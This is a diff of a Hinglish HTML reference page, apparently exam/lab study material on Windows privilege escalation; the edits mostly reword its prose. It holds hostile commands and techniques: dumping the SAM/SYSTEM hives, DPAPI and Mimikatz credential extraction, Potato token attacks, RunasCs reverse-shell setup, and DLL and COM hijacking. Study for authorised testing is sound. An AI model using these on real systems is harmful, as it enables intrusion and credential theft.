 Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
 </code></pre>
-<p>Agar service sirf loopback par sunti hai, to use target se hi test karo aur PID ko application/config se correlate karo. High-value service ko sirf isliye ignore mat karo ki Kali us tak direct nahi pahunch sakta.</p>
-<h3>Dobara enumeration ka trigger</h3>
+<p>Agar service sirf loopback par sun rahi hai, to use target se hi test karo aur PID ko application/config se mila kar dekho. Kisi high-value service ko sirf isliye ignore mat karo kyunki Kali us tak seedha nahi pahunch sakta.</p>
+<h3>Dobara enumeration kab karna hai</h3>
 <pre class="ref-code"><code class="language-text">NAYA USER / NAYA GROUP / ADMIN / SYSTEM / NAYA CREDENTIAL / NAYA ROUTE
   → whoami /all again
   → credential visibility checks repeat karo
@@ -1397,7 +1397,7 @@ Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uni
   → agar domain joined hai, to nayi identity se AD dobara enumerate karo
 </code></pre>
 <h3>Kernel / driver / missing patch</h3>
-<p>Higher-signal configuration paths ke baad aakhri sahara. Testing se pehle exact build, architecture, patch level, driver/component, exploit prerequisites aur crash/recovery plan confirm karo.</p>
+<p>Zyada signal wale configuration raaston ke baad hi ye aakhri sahara hai. Test karne se pehle exact build, architecture, patch level, driver/component, exploit ke prerequisites aur crash/recovery plan confirm karo.</p>
 </details>
 <details id="ref-13-1-automated-tools-run-these-first">
 <summary>⚙ 13.2 Automated Enumeration --- Chalao, Phir Manually Validate Karo</summary>
@@ -1431,7 +1431,7 @@ schtasks /query /fo LIST /v
 net user
 net localgroup administrators
 </code></pre>
-<p>Architecture is block ke top par pehle hi check ho chuki hai — <code>winpeasx64.exe</code> 64-bit par, <code>winpeasx86.exe</code> 32-bit par. Non-interactive reverse shell me jo output redirect nahi hota, woh scroll hokar nikal jata hai aur dobara nahi padha ja sakta — upar wala har tool apna output save karta hai ( <code>&gt; *.txt</code> / <code>Tee-Object</code> redirections dekho).</p>
+<p>Architecture is block ke upar pehle hi check ho chuki hai — <code>winpeasx64.exe</code> 64-bit ke liye hai, <code>winpeasx86.exe</code> 32-bit ke liye hai. Non-interactive reverse shell me jo output redirect nahi hota, wo scroll hokar nikal jata hai aur dobara padha nahi ja sakta — upar wala har tool apna output save kar leta hai ( <code>&gt; *.txt</code> / <code>Tee-Object</code> wale redirections dekho).</p>
 <pre class="ref-code"><code class="language-text">AccessChk
 Process Explorer (sirf GUI — interactive session chahiye)
 Procmon (GUI only — needs an interactive session; the Procmon steps live in 13.10)
@@ -1440,7 +1440,7 @@ SharpDPAPI
 </code></pre>
 <span id="ref-13-16-automated-tools-run-these-first-2"></span>
 <h3>Automated Tools --- Manual Checks</h3>
-<p><b>Manual checks jo automated pass ke saath hain</b> (exact build/architecture, hotfixes, searchsploit triage). Watson notes is section me upar hain; local-file PowerUp form 13.1 me hai.</p>
+<p><b>Manual checks jo automated pass ke saath hain</b> (exact build/architecture, hotfixes, searchsploit triage). Watson ke notes is section me upar hain; local-file wala PowerUp form 13.1 me hai.</p>
 <pre class="ref-code"><code class="language-powershell"># ── QUICK MANUAL CHECK (YAHAN SE SHURU KARO) ──
 whoami /priv
 whoami /groups
@@ -1580,14 +1580,14 @@ SERVICE_NAME: VulnSvc
         DISPLAY_NAME       : Vuln Service
         DEPENDENCIES       : RpcSs
         SERVICE_START_NAME : LocalSystem</code></pre>
-<p><strong>Chaaro fields jo path decide karte hain:</strong></p>
+<p><strong>Ye chaaro fields hi raasta decide karte hain:</strong></p>
 <ul>
-<li><code>BINARY_PATH_NAME</code> — asal me kya chalta hai. Pehle arguments hatao (<code>--config ...</code> path ka hissa nahi hai), phir check karo: path quoted hai kya? Spaces wala unquoted path (<code>C:\Program Files\Vuln App\service.exe</code>) Windows ko pehle <code>C:\Program.exe</code>, phir <code>C:\Program Files\Vuln.exe</code> try karwata hai, asal binary se pehle — writable earlier segment hi privesc path hai. Quoted hai, ya spaces nahi hain, to ye trick dead hai; uske badle binary aur directory ACLs <code>icacls</code> se check karo (13.11).</li>
-<li><code>SERVICE_START_NAME</code> — kis ke roop me chalta hai. <code>LocalSystem</code> matlab SYSTEM, yahi prize hai. Named service account (<code>DOMAIN\svc_backup</code>) us identity tak lateral move hai. Low-privilege user account privesc ke liye aam taur par dead end hai.</li>
-<li><code>START_TYPE</code> — kab chalta hai, yahi tumhara trigger hai. <code>AUTO_START</code> boot par chalta hai, to reboot use trigger karega. <code>DEMAND_START</code> sirf start karne par chalta hai, to start permission ya natural trigger chahiye. <code>DISABLED</code> chalega hi nahi — park kar do.</li>
-<li><code>DEPENDENCIES</code> — woh services jo pehle start honi chahiye; sirf tab kaam ki jab dependency hi chain ki writable ya stoppable kadi ho.</li>
+<li><code>BINARY_PATH_NAME</code> — asal me kya chalta hai. Pehle arguments hatao (<code>--config ...</code> ) path ka hissa nahi hai), phir check karo: path quoted hai kya? Spaces wala unquoted path (<code>C:\Program Files\Vuln App\service.exe</code>) Windows se pehle <code>C:\Program.exe</code>, phir <code>C:\Program Files\Vuln.exe</code> try karwata hai, asal binary se pehle — aur writable earlier segment hi privesc ka raasta hai. Path quoted hai ya spaces nahi hain, to ye trick kaam nahi karegi; uski jagah binary aur directory ki ACLs <code>icacls</code> se check karo (13.11).</li>
+<li><code>SERVICE_START_NAME</code> — kis ke roop me chalta hai. <code>LocalSystem</code> matlab SYSTEM hai, yahi asli prize hai. Named service account (<code>DOMAIN\svc_backup</code>) hai to wo us identity tak ka lateral move hai. Low-privilege user account hai to privesc ke liye aam taur par dead end hai.</li>
+<li><code>START_TYPE</code> — kab chalta hai, yahi tumhara trigger hai. <code>AUTO_START</code> boot par chalta hai, to reboot use trigger kar dega. <code>DEMAND_START</code> sirf start karne par chalta hai, to start permission ya natural trigger chahiye hoga. <code>DISABLED</code> chalega hi nahi — park kar do.</li>
+<li><code>DEPENDENCIES</code> — wo services jo pehle start honi chahiye; ye sirf tab kaam ki hain jab dependency hi chain ki writable ya stoppable kadi ho.</li>
 </ul>
-<p><strong>Signal reading:</strong> <code>SERVICE_START_NAME : LocalSystem</code> plus binary ya directory jo tum likh sakte ho, ya unquoted path jiska earlier segment writable ho, ye privesc path hai. Low-privilege account se chalta hai to zyada se zyada lateral movement hai, ACLs kuch bhi kahen. Kuch replace karne se pehle binary aur uski directory par <code>icacls</code> se ACLs validate karo (13.11), aur original ka backup lo.</p>
+<p><strong>Signal reading:</strong> <code>SERVICE_START_NAME : LocalSystem</code> ke saath binary ya directory jo tum likh sakte ho, ya unquoted path jiska earlier segment writable ho — yehi privesc ka raasta hai. Low-privilege account se chalta hai to zyada se zyada lateral movement hoga, ACLs kuch bhi kehti hon. Kuch replace karne se pehle binary aur uski directory ki ACLs <code>icacls</code> se validate karo (13.11), aur original ka backup le lo.</p>
 </details>
 <details id="ref-13-3-scheduled-tasks-autoruns">
 <summary>📋 13.4 Scheduled Tasks &amp; Autoruns</summary>
@@ -1641,14 +1641,14 @@ Start Time:                           9:00:00 AM
 Start Date:                           12/1/2026
 End Date:                             N/A
 Days:                                 Every 1 day(s)</code></pre>
-<p><strong>Woh fields jo path decide karte hain:</strong></p>
+<p><strong>Wo fields jo raasta decide karte hain:</strong></p>
 <ul>
-<li><code>TaskName</code> — woh naam jisse tum trigger karte ho aur refer karte ho, yahan <code>\VulnTask</code>.</li>
-<li><code>Task To Run</code> — asal me kya chalta hai. Arguments hatao, phir binary aur uski directory <code>icacls</code> se check karo (13.11). <code>Start In</code> working directory hai — writable working directory DLL ya config plant ki jagah ho sakti hai, binary khud locked down ho tab bhi.</li>
-<li><code>Run As User</code> — kis ke roop me chalta hai. <code>SYSTEM</code> ya <code>Administrator</code> prize hai; named service account lateral move hai; tumhara apna user koi escalation hi nahi hai.</li>
-<li><code>Schedule Type</code>, <code>Start Time</code>, <code>Next Run Time</code> aur <code>Status</code> — kab chalta hai, yahi tumhara trigger hai. <code>Status: Ready</code> aur paas ka Next Run Time matlab wait karna kaam karega. Permission hai to wait karne ke badle abhi trigger karo: <code>schtasks /run /tn "\VulnTask"</code>. <code>Status: Disabled</code> ya trigger mahino door hai to park kar do, jab tak on demand na chala sako.</li>
+<li><code>TaskName</code> — wo naam jisse tum use trigger karte ho aur jisse use bulate ho, yahan <code>\VulnTask</code>.</li>
+<li><code>Task To Run</code> — asal me kya chalta hai. Arguments hatao, phir binary aur uski directory <code>icacls</code> se check karo (13.11). <code>Start In</code> working directory hai — writable working directory DLL ya config rakhne ki jagah ho sakti hai, chahe binary khud locked down hi kyun na ho.</li>
+<li><code>Run As User</code> — kis ke roop me chalta hai. <code>SYSTEM</code> ya <code>Administrator</code> hi prize hai; named service account hai to lateral move hai; tumhara apna user hai to koi escalation hi nahi hai.</li>
+<li><code>Schedule Type</code>, <code>Start Time</code>, <code>Next Run Time</code> aur <code>Status</code> — kab chalta hai, yahi tumhara trigger hai. <code>Status: Ready</code> hai aur Next Run Time paas hai, matlab wait karna kaam karega. Permission hai to wait karne ki jagah abhi trigger kar do: <code>schtasks /run /tn "\VulnTask"</code>. <code>Status: Disabled</code> hai ya trigger mahino door hai, to park kar do, jab tak use on demand na chala sako.</li>
 </ul>
-<p><strong>Signal reading:</strong> <code>Run As User: SYSTEM</code> plus task binary, script ya directory jo tum likh sakte ho, ye privesc path hai — write ko <code>icacls</code> se prove karo (13.11), original ka backup lo, replace ya plant karo, phir <code>schtasks /run</code> se trigger karo ya schedule ka wait karo. Tumhare apne user se chalta hai, ya binary aur directory locked down hain, to enumerate karte raho.</p>
+<p><strong>Signal reading:</strong> <code>Run As User: SYSTEM</code> ke saath task binary, script ya directory jo tum likh sakte ho — yehi privesc ka raasta hai. Write ho sakta hai, ye <code>icacls</code> se confirm karo (13.11), original ka backup lo, replace ya plant karo, phir <code>schtasks /run</code> se trigger karo ya schedule ka wait karo. Tumhare apne user se chalta hai, ya binary aur directory dono locked down hain, to enumeration karte raho.</p>
 </details>
 <details id="ref-13-18-registry-alwaysinstallelevated">
 <summary>📋 13.5 Registry &amp; AlwaysInstallElevated</summary>
@@ -1709,7 +1709,7 @@ Service/RPC prerequisites
         ↓
 Compatible technique chuno
 </code></pre>
-<p>Families ko jaano:</p>
+<p>Families ko pehchano:</p>
 <pre class="ref-code"><code class="language-text">GodPotato     — invocations 13.6 me hain (Windows 2012+, SeImpersonate)
 PrintSpoofer  — invocations 13.6 me hain (Win10/2016/2019, Spooler chal raha ho)
 RoguePotato   — invocations in 13.6 (Win10 1809+/2019, OXID resolver)
@@ -1717,7 +1717,7 @@ JuicyPotato   — invocations 13.6 me hain (Win10 1809 se purana, per-build CLSI
 SweetPotato   — invocations 13.6 me hain (combined EfsRpc aur doosre)
 # Build → family: 14393 (2016) → PrintSpoofer/Juicy; 17763 (1809) → RoguePotato; 19041–19045 (2004–22H2) → RoguePotato; 20348 (2022) → GodPotato/SweetPotato.
 </code></pre>
-<p>Ye mat maano ki ek Potato har Windows release par kaam karega.</p>
+<p>Ye mat maan lo ki ek hi Potato har Windows release par kaam karega.</p>
 <span id="ref-13-19-token-impersonation-potato-attacks"></span>
 <h3>Token Impersonation --- Potato Attacks</h3>
 <blockquote>
@@ -1728,11 +1728,11 @@ SweetPotato   — invocations 13.6 me hain (combined EfsRpc aur doosre)
 <tbody>
 <tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken</td></tr>
 <tr><td>PrintSpoofer</td><td>Windows 10 / Server 2016, 2019</td><td>Spooler chal raha ho; SeImpersonate</td></tr>
-<tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 aur usse purana</td><td>Exact OS ke liye sahi CLSID; SeImpersonate</td></tr>
+<tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 aur usse purana</td><td>Exact OS ke hisaab se sahi CLSID chahiye; SeImpersonate</td></tr>
 <tr><td>RoguePotato</td><td>Windows 10 1809+ / Server 2019</td><td>SeImpersonate; remote OXID resolver reachable ho</td></tr>
-<tr><td>SweetPotato</td><td>Combined (EfsRpc aur doosre)</td><td>SeImpersonate; build se matching technique</td></tr>
+<tr><td>SweetPotato</td><td>Combined (EfsRpc aur doosre)</td><td>SeImpersonate; build se match karti technique chahiye</td></tr>
 </tbody></table>
-<p><b>Pehle validation:</b> har Potato chalao <code>whoami</code> ke saath, kisi bhi reverse shell se pehle — reverse shell sirf tab jab SYSTEM prove ho jaye. Kali par pre-flight (real values — warna Windows sections me $LPORT kabhi runnable command ki tarah export nahi hota): <code>export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT</code>. Neeche har <code>$LHOST/$LPORT</code> unhi values ko use karta hai.</p>
+<p><b>Pehle validation:</b> har Potato chalao <code>whoami</code> ke saath, kisi bhi reverse shell se pehle — reverse shell sirf tab lo jab SYSTEM confirm ho jaye. Kali par pre-flight kar lo (real values ke saath — warna Windows sections me $LPORT kabhi runnable command ki tarah export nahi hoga): <code>export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT</code>. Neeche wala har <code>$LHOST/$LPORT</code> unhi values ko use karega.</p>
 <pre class="ref-code"><code class="language-powershell"># ── PRIVILEGES CHECK KARO ──
 whoami /priv | findstr "SeImpersonatePrivilege\|SeAssignPrimaryTokenPrivilege"
 # Ye inke paas hote hain: IIS AppPool, MSSQL Service, Network Service accounts
@@ -1792,18 +1792,18 @@ SeCreateSymbolicLinkPrivilege
 </code></pre>
 <p>Har privilege ke liye poochho:</p>
 <blockquote>
-<p>Current context me ye privilege exactly kaunsi protected operation ki ijazat deta hai?</p>
+<p>Current context me ye privilege exactly kaunsi protected operation ki ijazat deti hai?</p>
 </blockquote>
 <table>
 <thead><tr><th>Privilege</th><th>Minimal validation primitive</th></tr></thead>
 <tbody>
-<tr><td><code>SeImpersonatePrivilege</code></td><td>Client token impersonate karo — Potato decision tree (13.6) dekho; validate karo <code>whoami</code> se, impersonated identity ke roop me.</td></tr>
-<tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Naye process ko primary token assign karo — wahi Potato path; naye process ka token validate karo <code>whoami /all</code>.</td></tr>
-<tr><td><code>SeBackupPrivilege</code></td><td>ACLs bypass karke protected files padho — YAHIN validate karo  : <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> phir <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (poore commands 13.7 me hain); ya <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit sirf DC par hota hai — member host par uske peeche mat bhaago.</td></tr>
-<tr><td><code>SeRestorePrivilege</code></td><td>ACLs bypass karke protected files likho — pehle NON-destructively validate karo: protected path par ek test file likho (13.7 dekho), bina test kiye system binary kabhi overwrite mat karo.</td></tr>
-<tr><td><code>SeDebugPrivilege</code></td><td>Doosre processes open/debug karo — <code>whoami /priv | findstr SeDebug</code>, phir <code>tasklist /v</code> aur pehle ek non-LSASS process par process-handle test (13.7 / AD 9.6 LSASS gate dekho).</td></tr>
-<tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Kisi object ki ownership lo — apni banayi test file par validate karo, phir ACL change check karo <code>icacls</code>.</td></tr>
-<tr><td><code>SeLoadDriverPrivilege</code></td><td>Kernel driver load karo — signed driver chahiye. <code>sc create</code> ke liye admin chahiye, jo low-priv user ke paas nahi hota, isliye us tareeke se validate bilkul mat karo. Uske bajaye non-admin check: kya asal me koi vulnerable signed driver present hai? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — koi third-party/unsigned driver nahi = koi path nahi, privilege kuch bhi kahe.</td></tr>
+<tr><td><code>SeImpersonatePrivilege</code></td><td>Client token impersonate karo — Potato decision tree (13.6) dekho; isse validate karo: <code>whoami</code> se confirm karo ki tum impersonated identity bankar chal rahe ho.</td></tr>
+<tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Naye process ko primary token assign karo — wahi Potato wala raasta hai; naye process ka token isse validate karo: <code>whoami /all</code>.</td></tr>
+<tr><td><code>SeBackupPrivilege</code></td><td>ACLs bypass karke protected files padho — YAHIN validate karo  : <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> phir <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (poore commands 13.7 me hain); ya phir <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit sirf DC par hota hai — member host par uske peeche mat bhaago.</td></tr>
+<tr><td><code>SeRestorePrivilege</code></td><td>ACLs bypass karke protected files likho — pehle bina kuch bigaade validate karo: protected path par ek test file likho (13.7 dekho), bina test kiye system binary kabhi overwrite mat karo.</td></tr>
+<tr><td><code>SeDebugPrivilege</code></td><td>Doosre processes open/debug karo — pehle <code>whoami /priv | findstr SeDebug</code>, phir <code>tasklist /v</code> aur pehle ek non-LSASS process par process-handle test karo (13.7 / AD 9.6 LSASS gate dekho).</td></tr>
+<tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Kisi object ki ownership lo — apni banayi test file par validate karo, phir isse ACL change check karo: <code>icacls</code>.</td></tr>
+<tr><td><code>SeLoadDriverPrivilege</code></td><td>Kernel driver load karo — signed driver chahiye hoga. <code>sc create</code> ke liye admin chahiye, jo low-priv user ke paas nahi hota, isliye us tareeke se validate bilkul mat karo. Uski jagah non-admin check karo: kya asal me koi vulnerable signed driver present hai? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — koi third-party/unsigned driver nahi hai matlab koi raasta nahi hai, privilege kuch bhi kehti ho.</td></tr>
 <tr><td><code>SeManageVolumePrivilege</code></td><td>Volume security-descriptor rewrite — <code>whoami /priv</code> me privilege ka hona hi signal hai, Disabled ho tab bhi (program use enable kar sakta hai). Ye volume par <code>FSCTL_SD_GLOBAL_CHANGE</code> ko gate karta hai, jo security descriptors poore volume me dobara likh sakta hai (public tool <code>SeManageVolumeExploit</code> by CsEnox), e.g. <code>BUILTIN\Users</code> ko <code>C:\</code> par Full Control mil jana — prove karo <code>icacls C:\</code> / <code>icacls C:\Windows</code> before/after se, phir us writable location se aage badho jahan se SYSTEM process load karta hai (DLL replacement/hijack class, 13.10). <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> aam users ke liye bhi succeed ho jaate hain, isliye ye kuch prove nahi karte. Noisy hai aur ACLs poore volume me bigaad deta hai — pehle baseline <code>icacls</code> record karo, sirf exam/lab me (poora block neeche Sensitive Privilege Abuse me hai).</td></tr>
 <tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Symbolic links banao — validate karo <code>mklink</code> se ek test path par, phir check karo ki koi privileged process use follow karta hai ya nahi (link path kholne wale privileged process ke liye pspy/Procmon). Sirf link banana sirf privilege prove karta hai.</td></tr>
 </tbody></table>
@@ -1899,7 +1899,7 @@ Save kiye hue RDP credentials
 Application secrets
 Certificates/private keys
 </code></pre>
-<p>Jaane wale tools:</p>
+<p>Kaam ke tools:</p>
 <pre class="ref-code"><code class="language-text">SharpDPAPI
 Mimikatz dpapi::
 Seatbelt
@@ -1912,7 +1912,7 @@ SharpDPAPI.exe credentials /unprotect
 #   dpapi::cred /in:C:\Users\&lt;user&gt;\AppData\Roaming\Microsoft\Credentials\&lt;blob&gt; /unprotect
 # Agar koi masterkey ya context available nahi hai, to AD ya credential workflow par chhodo —
 # blobs par guess karte mat raho.</code></pre>
-<p>Mental model:</p>
+<p>Dimag me ye tasveer rakho:</p>
 <pre class="ref-code"><code class="language-text">Credential blob
       ↓
 DPAPI protection
@@ -1923,7 +1923,7 @@ User/machine/domain context
       ↓
 Decryptable secret
 </code></pre>
-<h3>Practical credential-store triage</h3>
+<h3>Credential store ki practical triage</h3>
 <pre class="ref-code"><code class="language-cmd">whoami
 whoami /user
 cmdkey /list
@@ -1933,17 +1933,17 @@ dir /a "%APPDATA%\\Microsoft\\Credentials"
 dir /a "%APPDATA%\\Microsoft\\Protect"
 dir /a "%LOCALAPPDATA%\\Microsoft\\Credentials"
 </code></pre>
-<p>Current user ke profile ke liye PowerShell equivalent:</p>
+<p>Current user ke profile ke liye PowerShell me wahi cheez:</p>
 <pre class="ref-code"><code class="language-powershell">Get-ChildItem "$env:APPDATA\\Microsoft\\Credentials" -Force -ErrorAction SilentlyContinue
 Get-ChildItem "$env:APPDATA\\Microsoft\\Protect" -Force -ErrorAction SilentlyContinue
 Get-ChildItem "$env:LOCALAPPDATA\\Microsoft\\Credentials" -Force -ErrorAction SilentlyContinue
 </code></pre>
-<p><strong>DPAPI relationship:</strong> credential blobs aam taur par ek master key se protected hote hain jo user ya machine context se judi hoti hai. SID record karo <code>whoami /user</code> se, aur matching profile ki <code>Protect</code> directory inspect karo. File ka present hona ye prove nahi karta ki woh decryptable hai: zaroori user password, machine context, domain backup key ya koi aur prerequisite missing ho sakta hai. Ye mat maano ki sirf blob aur master-key file copy karna kaafi hai.</p>
+<p><strong>DPAPI relationship:</strong> credential blobs aam taur par ek master key se protected hote hain jo user ya machine context se judi hoti hai. SID record karo <code>whoami /user</code> aur matching profile ki <code>Protect</code> directory inspect karo. File present hai, isse ye confirm nahi hota ki wo decrypt ho jayegi: zaroori user password, machine context, domain backup key ya koi aur prerequisite missing ho sakta hai. Ye mat maan lo ki sirf blob aur master-key file copy kar lena kaafi hoga.</p>
 <h3>Stored credentials aur <code>runas /savecred</code></h3>
 <pre class="ref-code"><code class="language-cmd">cmdkey /list
 runas /?
 </code></pre>
-<p>Agar saved credential listed hai, to uska target/service pehchano aur ye bhi ki current account ko use dobara use karne ki ijazat hai ya nahi. <code>/savecred</code> option pehle wale <code>runas</code> operation ke dauraan diye gaye credentials store karta hai; ye har credential ko invoke karne ka universal tareeka nahi hai jo <code>cmdkey</code> me dikhta hai.</p>
+<p>Agar saved credential dikh raha hai, to uska target/service pehchano aur ye bhi dekho ki current account use dobara use kar sakta hai ya nahi. <code>/savecred</code> option pehle wale operation me <code>runas</code> diye gaye credentials ko store karta hai; ye har us credential ko chalane ka universal tareeka nahi hai jo <code>cmdkey</code> me dikhta hai.</p>
 <pre class="ref-code"><code class="language-cmd"># PRECONDITION: /savecred sirf tab kaam karta hai jab `cmdkey /list` pehle se ek saved
 # credential dikhaye jiska TARGET NAME runas user ke barabar ho (targets aam taur par
 # TERMSRV/host, Domain:target=..., ya LegacyGeneric:target=... hote hain) — warna runas woh password maangega
@@ -1952,9 +1952,9 @@ cmdkey /list
 cmdkey /list:DOMAIN   # per-target listing (akela cmdkey /list sirf current logon session cover karta hai)
 runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
 </code></pre>
-<p>Sirf tab use karo jab exact account aur permitted execution context pakka ho. Milne wali identity verify karo <code>whoami</code> aur <code>whoami /all</code> se; successful process launch se elevated privileges ka andaza mat lagao. Passwords command-line arguments me daalne ya privileged credentials bina zaroorat save karne se bacho.</p>
-<h3>Password pata hai, non-interactive shell hai — <code>RunasCs</code></h3>
-<p>Saada <code>runas</code> password interactively maangta hai; non-interactive shell me (reverse shell, WinRM, service context) woh prompt hang ho jata hai ya fail ho jata hai, isliye jo password tumhe pehle se pata hai woh daala hi nahi ja sakta. <code>RunasCs</code> iske badle password ko argument ke roop me leta hai aur usi shell se kaam karta hai. Pehle <code>whoami /all</code> se validate karo, nayi identity aur uski privileges prove karo, aur sirf tab shell lo — listener pehle. Ye is host par doosri identity ke roop me local execution hai; usi credential ko remote service par validate karna Evil-WinRM / impacket-wmiexec wala path hai, aur is tool ki one-line decision row AD / Windows Fallback Toolbox ki baaki decision rows ke saath hai.</p>
+<p>Sirf tab use karo jab exact account aur allowed execution context pakka ho. Jo nayi identity mile, use isse verify karo: <code>whoami</code> aur <code>whoami /all</code> process chal gaya matlab elevated privileges mil gaye, aisa mat samjho. Passwords ko command-line arguments me daalne ya privileged credentials ko bina zaroorat save karne se bacho.</p>
+<h3>Password pata hai aur shell non-interactive hai — ye use karo: <code>RunasCs</code></h3>
+<p>Seedha <code>runas</code> password interactive tareeke se maangta hai; non-interactive shell me (reverse shell, WinRM, service context) wo prompt hang ho jata hai ya fail ho jata hai, isliye jo password tumhe pehle se pata hai wo daala hi nahi ja sakta. <code>RunasCs</code> iski jagah password ko argument ke roop me leta hai aur usi shell se kaam karta hai. Pehle isse <code>whoami /all</code> validate karo, nayi identity aur uski privileges confirm karo, aur sirf tab shell lo — listener pehle chalao. Ye is host par dusri identity bankar local execution hai; usi credential ko remote service par validate karna Evil-WinRM / impacket-wmiexec wala raasta hai, aur is tool ki one-line decision row AD / Windows Fallback Toolbox ki baaki decision rows ke saath di hai.</p>
 <pre class="ref-code"><code class="language-cmd"># Pehle validate karo — harmless command, identity + privileges prove karo:
 .\RunasCs.exe $AUTH_USER "$AUTH_PASS" "cmd /c whoami /all" -d $DOMAIN
 # Us user ke roop me reverse shell — Kali listener PEHLE, phir:
@@ -1965,17 +1965,17 @@ runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
 # --bypass-uac local-admin ke UAC-filtered tokens ke liye hai; sirf
 # tab use karo jab whoami /all filtered token dikhaye, default me nahi.
 </code></pre>
-<p>Dhyaan do: password command line me rehta hai, process list me dikhta hai — sirf exam/lab me use karo, aur apne notes me use exposed record karo. <code>$AUTH_USER</code>, <code>$AUTH_PASS</code>, <code>$DOMAIN</code>, <code>$LHOST</code> aur <code>$LPORT</code> placeholders hain: Windows par asal values type karo, ye wahan expand nahi hote.</p>
-<h3>Credential escalation decision points</h3>
+<p>Dhyaan do: password command line me rehta hai aur process list me dikhta hai — sirf exam/lab me use karo, aur apne notes me likh lo ki ye exposed hai. <code>$AUTH_USER</code>, <code>$AUTH_PASS</code>, <code>$DOMAIN</code>, <code>$LHOST</code> aur <code>$LPORT</code> placeholders hain: Windows par asal values type karo, ye wahan apne aap expand nahi honge.</p>
+<h3>Credential escalation par faisla lene ke points</h3>
 <ul>
-<li>[ ] Kya credential store current user ke liye accessible hai?</li>
-<li>[ ] Kya matching DPAPI master key aur zaroori user/machine context hai?</li>
-<li>[ ] Kya recovered credential kisi alag ya zyada privileged identity ka hai?</li>
-<li>[ ] Kya credential general interactive logon ke bajaye kisi specific service (RDP, SMB, application) tak scoped hai?</li>
-<li>[ ] Kya credential bina broad guessing ke in-scope service par validate ho sakta hai?</li>
-<li>[ ] Kya naye session ke groups, privileges ya profile access alag hain?</li>
+<li>[ ] Kya current user credential store tak pahunch sakta hai?</li>
+<li>[ ] Kya matching DPAPI master key hai aur zaroori user/machine context bhi hai?</li>
+<li>[ ] Kya jo credential mila hai wo kisi alag ya zyada privileged identity ka hai?</li>
+<li>[ ] Kya credential aam interactive logon ki jagah kisi khaas service (RDP, SMB, application) tak hi seemit hai?</li>
+<li>[ ] Kya credential ko bina andha-dhundh guess kiye in-scope service par validate kar sakte ho?</li>
+<li>[ ] Kya naye session ke groups, privileges ya profile access purane se alag hain?</li>
 </ul>
-<h3>SAM, SYSTEM, SECURITY aur LSA secrets</h3><p>Local SAM, SYSTEM aur SECURITY hives aur LSA secrets sirf SYSTEM se ya backup-style privilege se padhe ja sakte hain — commands aur gates 13.7 aur 13.12 me hain, aur Kali se dump karna AD phase me covered hai. Member host par NTDS.dit ke peeche mat pado; woh sirf domain controller par hota hai. Recovered local hash ek credential hai: ek service par validate karo, credential ledger me record karo, aur nayi identity se dobara enumerate karo.</p>
+<h3>SAM, SYSTEM, SECURITY aur LSA secrets</h3><p>Local SAM, SYSTEM aur SECURITY hives aur LSA secrets sirf SYSTEM bankar ya backup-style privilege se padhe ja sakte hain — commands aur gates 13.7 aur 13.12 me hain, aur Kali se dump karna AD phase me cover hai. Member host par NTDS.dit ke peeche mat pado; wo sirf domain controller par hota hai. Jo local hash mila hai wo bhi ek credential hai: use ek service par validate karo, credential ledger me record karo, aur nayi identity se dobara enumerate karo.</p>
 </details>
 <details id="ref-13-8-laps-local-administrator-credential-discovery">
 <summary>🗄️ 13.9 LAPS / Local Administrator Credential Discovery</summary>
@@ -1993,7 +1993,7 @@ Password expiration metadata
 Computer object kaun modify kar sakta hai?
 Kya current principal ke paas delegated read rights hain?
 </code></pre>
-<p>Ye mat maano ki "LAPS hai" ka matlab hai current user password padh sakta hai.</p>
+<p>Ye mat maan lo ki "LAPS hai" matlab current user password padh sakta hai.</p>
 <pre class="ref-code"><code class="language-bash"># Runnable LAPS read (Kali) — is app me ekmatra LAPS command AD 9.6A me hai:
 # Precondition: current identity ke paas computer object ke LAPS attribute par
 # delegated read rights hone chahiye — warna ye kuch return nahi karta.
@@ -2092,7 +2092,7 @@ x86_64-w64-mingw32-gcc -shared -o &lt;MISSING_DLL_NAME&gt;.dll evil.c -lws2_32
 # (plus Process Name = target process). Sirf writable searched location me
 # missing DLL hi asli candidate hai.
 </code></pre>
-<h3>COM hijacking</h3><p>Jo privileged process COM class activate karta hai, use redirect kiya ja sakta hai agar tum woh per-user registration likh sako jo woh pehle padhta hai. Check karo process kaun se CLSIDs use karta hai aur HKCU registration pehle se hai ya nahi:</p><pre class="ref-code"><code class="language-cmd">reg query "HKCU\SOFTWARE\Classes\CLSID" /s
+<h3>COM hijacking</h3><p>Jo privileged process COM class activate karta hai, use redirect kiya ja sakta hai agar tum wo per-user registration likh sako jo wo sabse pehle padhta hai. Check karo ki process kaun se CLSIDs use karta hai aur HKCU registration pehle se hai ya nahi:</p><pre class="ref-code"><code class="language-cmd">reg query "HKCU\SOFTWARE\Classes\CLSID" /s
